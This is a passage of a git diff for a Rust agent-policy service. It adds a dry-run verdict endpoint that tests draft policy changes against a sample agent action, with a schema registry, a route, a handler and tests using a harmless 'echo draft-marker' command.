+ #[serde(rename_all = "camelCase", default)]
+ pub struct EvaluateBrowserRequest {
+diff --git a/crates/grdr-proto/src/common/methods.rs b/crates/grdr-proto/src/common/methods.rs
+index 1ee662742d10c5a5736125c228f3dcf74e3cbf7a..28d1f09e578a3227704d836f12bb23b188b37956 100644
+--- a/crates/grdr-proto/src/common/methods.rs
++++ b/crates/grdr-proto/src/common/methods.rs
+@@ -132,6 +132,18 @@ pub const ALL_METHODS: &[MethodDescriptor] = &[
+         false,
+         None
+     ),
++    rpc!(
++        VERDICT_SVC,
++        "EvaluateDryRun",
++        "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun",
++        IdempotencyLevel::NoSideEffects,
++        "verdict.evaluate",
++        AuditClass::Read,
++        RateClass::Interactive,
++        ConfirmClass::None,
++        false,
++        None
++    ),
+     rpc!(
+         VERDICT_SVC,
+         "EvaluateBrowser",
+diff --git a/crates/grdr-schema/registry/fields.json b/crates/grdr-schema/registry/fields.json
+index c3a17e60181bf3311cf1613594371f8fbe7b3910..92002f33ed9070df156ad0182b5c9d4279ee3f34 100644
+--- a/crates/grdr-schema/registry/fields.json
++++ b/crates/grdr-schema/registry/fields.json
+@@ -13307,6 +13307,231 @@
+       "scalar_type": "enum",
+       "repeated": false
+     },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.action_class",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "action_class",
++      "number": 4,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "enum",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.agent_name",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "agent_name",
++      "number": 3,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.control_point",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "control_point",
++      "number": 5,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "enum",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.device_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "device_id",
++      "number": 2,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.policy_change_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "policy_change_id",
++      "number": 7,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.session_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "session_id",
++      "number": 1,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.target",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunRequest",
++      "field": "target",
++      "number": 6,
++      "data_class": "content",
++      "content_kind": "argument",
++      "commitment_class": "content.argument",
++      "policy_readable": false,
++      "sealable": true,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.grant_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "grant_id",
++      "number": 6,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.mode_applied",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "mode_applied",
++      "number": 5,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "enum",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.next_step",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "next_step",
++      "number": 8,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.pack_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "pack_id",
++      "number": 4,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.reason",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "reason",
++      "number": 7,
++      "data_class": "derived",
++      "content_kind": null,
++      "commitment_class": "derived",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.rule_id",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "rule_id",
++      "number": 3,
++      "data_class": "structural",
++      "content_kind": null,
++      "commitment_class": "structural",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "string",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.verdict",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "verdict",
++      "number": 1,
++      "data_class": "derived",
++      "content_kind": null,
++      "commitment_class": "derived",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "enum",
++      "repeated": false
++    },
++    {
++      "path": "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.would_be",
++      "package": "grdr.api.verdict.v1alpha1",
++      "message": "EvaluateDryRunResponse",
++      "field": "would_be",
++      "number": 2,
++      "data_class": "derived",
++      "content_kind": null,
++      "commitment_class": "derived",
++      "policy_readable": false,
++      "sealable": false,
++      "type_name": null,
++      "scalar_type": "enum",
++      "repeated": false
++    },
+     {
+       "path": "grdr.api.verdict.v1alpha1.EvaluateRequest.action_class",
+       "package": "grdr.api.verdict.v1alpha1",
+diff --git a/crates/grdr-schema/src/registry.rs b/crates/grdr-schema/src/registry.rs
+index 1c5723318215486d24c4b31eaed97f02b29a780f..f6276e010d4731508796faa1c043fb5bdc642e3b 100644
+--- a/crates/grdr-schema/src/registry.rs
++++ b/crates/grdr-schema/src/registry.rs
+@@ -14468,6 +14468,246 @@ pub const REGISTERED_FIELDS: &[RegistryFieldSpec] = &[
+         repeated: false,
+         map_entry: None,
+     },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.action_class",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "action_class",
++        number: 4,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("enum"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.agent_name",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "agent_name",
++        number: 3,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.control_point",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "control_point",
++        number: 5,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("enum"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.device_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "device_id",
++        number: 2,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.policy_change_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "policy_change_id",
++        number: 7,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.session_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "session_id",
++        number: 1,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunRequest.target",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunRequest",
++        field: "target",
++        number: 6,
++        data_class: DataClass::Content,
++        content_kind: Some(ContentKind::Argument),
++        commitment_class: CommitmentClass::ContentArgument,
++        policy_readable: false,
++        sealable: true,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.grant_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "grant_id",
++        number: 6,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.mode_applied",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "mode_applied",
++        number: 5,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("enum"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.next_step",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "next_step",
++        number: 8,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.pack_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "pack_id",
++        number: 4,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.reason",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "reason",
++        number: 7,
++        data_class: DataClass::Derived,
++        content_kind: None,
++        commitment_class: CommitmentClass::Derived,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.rule_id",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "rule_id",
++        number: 3,
++        data_class: DataClass::Structural,
++        content_kind: None,
++        commitment_class: CommitmentClass::Structural,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("string"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.verdict",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "verdict",
++        number: 1,
++        data_class: DataClass::Derived,
++        content_kind: None,
++        commitment_class: CommitmentClass::Derived,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("enum"),
++        repeated: false,
++        map_entry: None,
++    },
++    RegistryFieldSpec {
++        path: "grdr.api.verdict.v1alpha1.EvaluateDryRunResponse.would_be",
++        package: "grdr.api.verdict.v1alpha1",
++        message: "EvaluateDryRunResponse",
++        field: "would_be",
++        number: 2,
++        data_class: DataClass::Derived,
++        content_kind: None,
++        commitment_class: CommitmentClass::Derived,
++        policy_readable: false,
++        sealable: false,
++        type_name: None,
++        scalar_type: Some("enum"),
++        repeated: false,
++        map_entry: None,
++    },
+     RegistryFieldSpec {
+         path: "grdr.api.verdict.v1alpha1.EvaluateRequest.action_class",
+         package: "grdr.api.verdict.v1alpha1",
+diff --git a/crates/grdr-sensor-macos/src/lib.rs b/crates/grdr-sensor-macos/src/lib.rs
+index 7b922628df62ad8263b3e1dbacfb3bc39b125eda..a220b10f7afec4431355d39e190dc4e68623ebe0 100644
+--- a/crates/grdr-sensor-macos/src/lib.rs
++++ b/crates/grdr-sensor-macos/src/lib.rs
+@@ -247,7 +247,7 @@ impl<S: MacOsEventSource> MacOsSensor<S> {
+         target: String,
+         summary: String,
+         timestamp: Timestamp,
+-    ) -> ActionAttempt {
++    ) -> Result<ActionAttempt, CodedError> {
+         DecideInput {
+             session_id: Some(session_id),
+             device_id: Some(self.device_id.clone()),
+@@ -258,13 +258,7 @@ impl<S: MacOsEventSource> MacOsSensor<S> {
+             target,
+             summary: Some(summary),
+         }
+-        .into_attempt(
+-            "sess-macos",
+-            &self.device_id,
+-            &self.device_name,
+-            "macOS sensor event",
+-            timestamp,
+-        )
++        .into_attempt("macOS sensor event", timestamp)
+     }
+ }
+ 
+@@ -314,7 +308,7 @@ impl<S: MacOsEventSource> SensorPort for MacOsSensor<S> {
+                             target,
+                             outcome.summary,
+                             timestamp,
+-                        ));
++                        )?);
+                     }
+                 }
+                 MacOsRawEvent::DeniedExecSynthesized { audit, agent_name } => {
+@@ -326,7 +320,7 @@ impl<S: MacOsEventSource> SensorPort for MacOsSensor<S> {
+                         audit.executable_path,
+                         format!("Denied exec (synthesized from EXIT): {}", audit.reason),
+                         audit.occurred_at,
+-                    ));
++                    )?);
+                 }
+                 MacOsRawEvent::FseventsConfigWatch {
+                     session_id,
+@@ -342,7 +336,7 @@ impl<S: MacOsEventSource> SensorPort for MacOsSensor<S> {
+                         target,
+                         "Tier 1 macOS FSEvents config integrity watch change".into(),
+                         timestamp,
+-                    ));
++                    )?);
+                 }
+                 MacOsRawEvent::FseventsGap {
+                     lost_events,
+@@ -371,7 +365,7 @@ impl<S: MacOsEventSource> SensorPort for MacOsSensor<S> {
+                         target,
+                         "Tier 1 macOS claimed transcript/hook event".into(),
+                         timestamp,
+-                    ));
++                    )?);
+                 }
+             }
+         }
+diff --git a/programs/grdr-server/src/confirm_targets.rs b/programs/grdr-server/src/confirm_targets.rs
+index f700e305c98ffaa7611d89e1e7695210a04ec0bc..b44e1c8b3bd0827a9d7ba0fe8edd0fafb1295f78 100644
+--- a/programs/grdr-server/src/confirm_targets.rs
++++ b/programs/grdr-server/src/confirm_targets.rs
+@@ -60,7 +60,9 @@ use grdr_proto::api::tenancy::{
+     CreateRoleRequest, DeleteRoleRequest, GetPrivacyConfigRequest, GetUserRequest,
+     ListRolesRequest, ListUsersRequest, UpdatePrivacyConfigRequest, UpdateRoleRequest,
+ };
+-use grdr_proto::api::verdict::{EvaluateBrowserRequest, EvaluateRequest, IngestBatchRequest};
++use grdr_proto::api::verdict::{
++    EvaluateBrowserRequest, EvaluateDryRunRequest, EvaluateRequest, IngestBatchRequest,
++};
+ use grdr_proto::canonical::fleet::{PendingCommandsRequest, ReportUpdateRequest};
+ use grdr_proto::canonical::operator::ListOperatorAuditRequest;
+ use grdr_proto::common::{ConfirmClass, KillAction, MethodDescriptor};
+@@ -249,6 +251,7 @@ impl_non_typed_confirm_target!(
+     DeleteRoleRequest,
+     // Verdict
+     EvaluateRequest,
++    EvaluateDryRunRequest,
+     EvaluateBrowserRequest,
+     IngestBatchRequest,
+ );
+diff --git a/programs/grdr-server/src/device_auth_tests.rs b/programs/grdr-server/src/device_auth_tests.rs
+index 90ffe193a05f36882ab2eab86d195e6cb783a5f3..27956455a3b9223f75128452ab4e2e189417502d 100644
+--- a/programs/grdr-server/src/device_auth_tests.rs
++++ b/programs/grdr-server/src/device_auth_tests.rs
+@@ -938,7 +938,8 @@ async fn a_stored_receipt_is_verified_only_against_its_own_device_keys() {
+         target: record.target.clone(),
+         summary: None,
+     }
+-    .into_attempt("sess-test", &b.id, "b", "test", record.decided_at);
++    .into_attempt("test", record.decided_at)
++    .expect("attempt identity");
+     {
+         let mut data = state.inner.write().await;
+         data.attempts.push(attempt);
+diff --git a/programs/grdr-server/src/gitops/draft.rs b/programs/grdr-server/src/gitops/draft.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..b8eb9468d56907ac612b6ff549436d08d13fa9d7
+--- /dev/null
++++ b/programs/grdr-server/src/gitops/draft.rs
+@@ -0,0 +1,50 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++use grdr_model::PolicyPack;
++
++use crate::auth::AuthContext;
++use crate::connect_error::ApiError;
++use crate::store::AppState;
++
++use super::binding::{failed_precondition, invalid_arg};
++use super::diff::compute_policy_diff;
++use super::store::{GitopsStore, authorize_change_proposer};
++use super::types::PolicyChangeState;
++
++impl GitopsStore {
++    /// The packs that would be live if the PolicyChange were applied to the live packs now.
++    /// Computed in memory: nothing is saved, checked, simulated or rolled out.
++    pub async fn draft_packs(
++        &self,
++        app_state: &AppState,
++        auth: &AuthContext,
++        change_id: &str,
++    ) -> Result<Vec<PolicyPack>, ApiError> {
++        let live = app_state
++            .inner
++            .read()
++            .await
++            .packs_for(&auth.tenant_id)
++            .to_vec();
++        let rec = self.load_change(auth, change_id)?.value;
++        authorize_change_proposer(&self.kv, &rec, auth)?;
++        if matches!(
++            rec.state,
++            PolicyChangeState::Applied | PolicyChangeState::Denied | PolicyChangeState::Superseded
++        ) {
++            return Err(failed_precondition(
++                "INVALID_CHANGE_STATE",
++                "This PolicyChange is already finished, so there is no draft left to test.",
++            ));
++        }
++        let (_, packs, check_errors) = compute_policy_diff(&live, &rec.operations)?;
++        if let Some(first) = check_errors.first() {
++            return Err(invalid_arg(
++                "DRAFT_FAILED_CHECK",
++                &format!("The draft does not pass its checks: {first}"),
++            ));
++        }
++        Ok(packs)
++    }
++}
+diff --git a/programs/grdr-server/src/gitops/draft_tests.rs b/programs/grdr-server/src/gitops/draft_tests.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..e77c1e389356757819b071cf7f99fae023d48341
+--- /dev/null
++++ b/programs/grdr-server/src/gitops/draft_tests.rs
+@@ -0,0 +1,115 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++use axum::Router;
++use axum::http::StatusCode;
++use serde_json::{Value, json};
++
++use crate::store::{AppState, StorageBackend};
++
++use super::tests::{send_req, test_security};
++
++const DRY_RUN_PATH: &str = "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun";
++
++fn app() -> Router {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    crate::routes::build_console_router_with_security(state, None, test_security())
++}
++
++async fn propose_blocking_draft_marker(app: &Router) -> String {
++    let (status, created) = send_req(
++        app,
++        "POST",
++        "/v1/policy-changes",
++        "human-admin",
++        Some("idem-draft-create"),
++        Some(json!({
++            "title": "Block draft marker",
++            "operations": [{
++                "kind": "upsert_rule",
++                "pack_id": "pack-essentials-slice0",
++                "id": "custom.block_draft_marker",
++                "title": "Block draft marker",
++                "description": "Draft rule under test",
++                "mode": "block",
++                "matcher": {
++                    "action_classes": ["exec"],
++                    "target_prefixes": [],
++                    "target_contains": ["draft-marker"],
++                    "agents": []
++                },
++                "reason_template": "Blocked by the draft"
++            }]
++        })),
++    )
++    .await;
++    assert_eq!(status, StatusCode::OK);
++    created["change"]["id"]
++        .as_str()
++        .expect("change id")
++        .to_owned()
++}
++
++async fn dry_run(app: &Router, policy_change_id: Option<&str>) -> (StatusCode, Value) {
++    send_req(
++        app,
++        "POST",
++        DRY_RUN_PATH,
++        "human-admin",
++        None,
++        Some(json!({
++            "agentName": "claude-code",
++            "actionClass": "exec",
++            "target": "echo draft-marker",
++            "policyChangeId": policy_change_id,
++        })),
++    )
++    .await
++}
++
++#[tokio::test]
++async fn a_draft_dry_run_shows_the_drafts_verdict_while_live_policy_is_unchanged() {
++    let app = app();
++    let change_id = propose_blocking_draft_marker(&app).await;
++
++    let (status, live) = dry_run(&app, None).await;
++    assert_eq!(status, StatusCode::OK);
++    let (status, draft) = dry_run(&app, Some(&change_id)).await;
++    assert_eq!(status, StatusCode::OK);
++    let (_, live_again) = dry_run(&app, None).await;
++
++    assert_eq!(live["verdict"], "VERDICT_ALLOW");
++    assert_eq!(draft["verdict"], "VERDICT_DENY");
++    assert_eq!(draft["ruleId"], "custom.block_draft_marker");
++    assert_eq!(live_again, live);
++}
++
++#[tokio::test]
++async fn an_unknown_draft_is_not_found_instead_of_falling_back_to_live_policy() {
++    let (status, _) = dry_run(&app(), Some("pc_missing")).await;
++
++    assert_eq!(status, StatusCode::NOT_FOUND);
++}
++
++#[tokio::test]
++async fn another_organisations_draft_cannot_be_tested() {
++    let app = app();
++    let change_id = propose_blocking_draft_marker(&app).await;
++
++    let (status, _) = send_req(
++        &app,
++        "POST",
++        DRY_RUN_PATH,
++        "org2-admin",
++        None,
++        Some(json!({
++            "agentName": "claude-code",
++            "actionClass": "exec",
++            "target": "echo draft-marker",
++            "policyChangeId": change_id,
++        })),
++    )
++    .await;
++
++    assert_eq!(status, StatusCode::NOT_FOUND);
++}
+diff --git a/programs/grdr-server/src/gitops/mod.rs b/programs/grdr-server/src/gitops/mod.rs
+index 9646ecad5ed2cf7a91c2114a6c699e998e3ce492..fd1cc06459b6bd9cfd6b3ac43f6dc61fc3c0d608 100644
+--- a/programs/grdr-server/src/gitops/mod.rs
++++ b/programs/grdr-server/src/gitops/mod.rs
+@@ -6,6 +6,7 @@ pub mod binding;
+ pub mod binding_verify;
+ pub mod diff;
+ mod diff_classify;
++mod draft;
+ pub mod lifecycle;
+ mod lock_apply;
+ pub mod lock_ops;
+@@ -17,6 +18,8 @@ pub mod simulate;
+ pub mod store;
+ pub mod types;
+ 
++#[cfg(test)]
++mod draft_tests;
+ #[cfg(test)]
+ mod lock_tests;
+ #[cfg(test)]
+diff --git a/programs/grdr-server/src/rest/tests.rs b/programs/grdr-server/src/rest/tests.rs
+index 1c078c07dcbdf61a2650f545866ab0d3d9aa94b5..3605800a9b3228964c7a6313f437c5e6cffabf2a 100644
+--- a/programs/grdr-server/src/rest/tests.rs
++++ b/programs/grdr-server/src/rest/tests.rs
+@@ -139,6 +139,8 @@ async fn openapi_etag_conditional_get_guard_and_idempotency() {
+                 .header(header::CONTENT_TYPE, "application/json")
+                 .body(Body::from(
+                     serde_json::to_vec(&json!({
++                        "session_id": "sess-rest-guard",
++                        "device_id": "dev-rest-guard",
+                         "agent_name": "claude-code",
+                         "action_class": "file.write",
+                         "control_point": "gateway",
+diff --git a/programs/grdr-server/src/routes.rs b/programs/grdr-server/src/routes.rs
+index b2020d8703030aa38a98be6ea16c9001bcf8ee00..797a650c9560c7d2491078d293a70784d3344281 100644
+--- a/programs/grdr-server/src/routes.rs
++++ b/programs/grdr-server/src/routes.rs
+@@ -178,6 +178,10 @@ pub(crate) fn try_build_console_router_with_federation(
+             "/grdr.api.verdict.v1alpha1.VerdictService/Evaluate",
+             post(rpc::verdict::evaluate),
+         )
++        .route(
++            "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun",
++            get(rpc::verdict::evaluate_dry_run).post(rpc::verdict::evaluate_dry_run),
++        )
+         .route(
+             "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateBrowser",
+             post(rpc::verdict::evaluate_browser),
+diff --git a/programs/grdr-server/src/rpc/verdict.rs b/programs/grdr-server/src/rpc/verdict.rs
+index 0626aac302efa3e5e044320242e842b51540b10d..1fc48a711b355a64268420bbd20e42f0de74a3e5 100644
+--- a/programs/grdr-server/src/rpc/verdict.rs
++++ b/programs/grdr-server/src/rpc/verdict.rs
+@@ -11,19 +11,20 @@ use grdr_wire::device_request::INGEST_PATH;
+ use jiff::Timestamp;
+ 
+ use grdr_model::proto_conv::{
+-    browser_eval_to_proto, proto_to_action_class, proto_to_attempt, proto_to_browser_dlp,
+-    proto_to_control_point, proto_to_receipt, receipt_to_proto,
++    browser_eval_to_proto, dry_run_to_proto, proto_to_action_class, proto_to_attempt,
++    proto_to_browser_dlp, proto_to_control_point, proto_to_receipt, receipt_to_proto,
+ };
+ use grdr_model::{BatchEventsInput, BrowserEvaluateRequest, DecideInput};
+ use grdr_proto::api::verdict::{
+-    EvaluateBrowserRequest, EvaluateRequest, EvaluateResponse, IngestBatchRequest,
+-    IngestBatchResponse,
++    EvaluateBrowserRequest, EvaluateDryRunRequest, EvaluateRequest, EvaluateResponse,
++    IngestBatchRequest, IngestBatchResponse,
+ };
+ use grdr_proto::common::CollectionKind;
+ 
+ use crate::connect_error::{ApiError, CODE_API_BAD_REQUEST};
+ use crate::device_auth::{EndpointRequest, audit_denial};
+ use crate::fleet_reply::{RequestBinding, sign_checkin_response};
++use crate::routes::gitops::store::GitopsStore;
+ use crate::rpc::{run_rpc, run_rpc_ctx};
+ use crate::store::AppState;
+ 
+@@ -69,6 +70,51 @@ pub async fn evaluate(State(state): State<AppState>, request: Request<Body>) ->
+     .await
+ }
+ 
++pub async fn evaluate_dry_run(State(state): State<AppState>, request: Request<Body>) -> Response {
++    run_rpc_ctx(
++        "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun",
++        state,
++        request,
++        |state, auth, req: EvaluateDryRunRequest| async move {
++            let action_class = proto_to_action_class(req.action_class).ok_or_else(|| {
++                ApiError::invalid_argument(
++                    CODE_API_BAD_REQUEST,
++                    "INVALID_ACTION_CLASS",
++                    "Missing or unknown action_class.",
++                    "Supply a valid ActionClass enum value.",
++                )
++            })?;
++            let draft = match req
++                .policy_change_id
++                .as_deref()
++                .filter(|id| !id.trim().is_empty())
++            {
++                Some(change_id) => Some(
++                    GitopsStore::new(&state)
++                        .draft_packs(&state, &auth, change_id)
++                        .await?,
++                ),
++                None => None,
++            };
++            let input = DecideInput {
++                session_id: req.session_id,
++                device_id: req.device_id,
++                device_name: None,
++                agent_name: req.agent_name,
++                action_class,
++                control_point: req.control_point.and_then(proto_to_control_point),
++                target: req.target,
++                summary: None,
++            };
++            let receipt = state
++                .evaluate_dry_run(&auth.tenant_id, input, draft)
++                .await?;
++            Ok((dry_run_to_proto(&receipt), None))
++        },
++    )
++    .await
++}
++
+ pub async fn evaluate_browser(State(state): State<AppState>, request: Request<Body>) -> Response {
+     run_rpc_ctx(
+         "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateBrowser",
+diff --git a/programs/grdr-server/src/store/dry_run.rs b/programs/grdr-server/src/store/dry_run.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..3b578278ded9c212b22cca92cec49730b47ba8f8
+--- /dev/null
++++ b/programs/grdr-server/src/store/dry_run.rs
+@@ -0,0 +1,70 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++use jiff::Timestamp;
++
++use grdr_core::{policy, session};
